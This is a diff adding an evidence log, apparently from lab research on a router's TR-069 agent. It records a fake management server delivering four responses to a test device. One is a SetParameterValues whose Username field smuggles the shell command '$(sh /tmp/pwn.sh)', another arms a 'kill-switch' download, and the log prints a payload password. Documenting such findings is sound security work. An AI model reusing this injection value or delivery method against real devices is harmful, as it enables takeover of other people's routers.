@@ -1,0 +1,29 @@
+# evidence/01-acs-session-log.txt
+# Verbatim transcript of the PC-hosted fake ACS (2026-12-11, 11:24:40-11:24:52).
+# The decisive delivery session: four client POSTs answered in order.
+# Mode: "arm" - lab CA+leaf cert installed in the device pin bundle,
+# queue = [InformResponse, SetParameterValues(Username=$(sh /tmp/pwn.sh)),
+#          Download, 204 No Content].
+
+[*] ARM mode: lab-CA leaf; queue sizes [538, 722, 781, 106]; SPV payload pw=JioRoot2026
+[11:24:40] fake ACS (arm) listening on 0.0.0.0:8443
+[11:24:48] CONN from 192.168.31.1:45126
+[11:24:48] TLS established (TLSv1.2) - cert accepted by the armed agent
+[11:24:48] REQUEST 1: POST /ftacs-digest/ACS HTTP/1.1  body=2095B
+[11:24:48] RESPONSE 1: 538B
+[11:24:48] REQUEST 2: POST /ftacs-digest/ACS HTTP/1.1  body=0B
+[11:24:49] RESPONSE 2: 722B
+[11:24:49] REQUEST 3: POST /ftacs-digest/ACS HTTP/1.1  body=531B
+[11:24:49] RESPONSE 3: 781B
+[11:24:49] REQUEST 4: POST /ftacs-digest/ACS HTTP/1.1  body=643B
+[11:24:50] RESPONSE 4: 106B
+[11:24:52] client closed - session complete
+
+# Notes (see findings/ for the full analysis):
+#  - RESPONSE 1 = InformResponse (538B)          -> reply to the bootstrap Inform
+#  - RESPONSE 2 = SetParameterValues (722B)      -> the Username injection value
+#                                                   "$(sh /tmp/pwn.sh)" (16 chars)
+#  - RESPONSE 3 = Download (781B)               -> arms the kill-switch in-session
+#  - RESPONSE 4 = 204 No Content (106B)         -> clean session end
+#  - TLSv1.2 with kRSA suites (the agent's only offer - see findings/02)
+#  - Each response answered exactly one client POST (strict request matching).
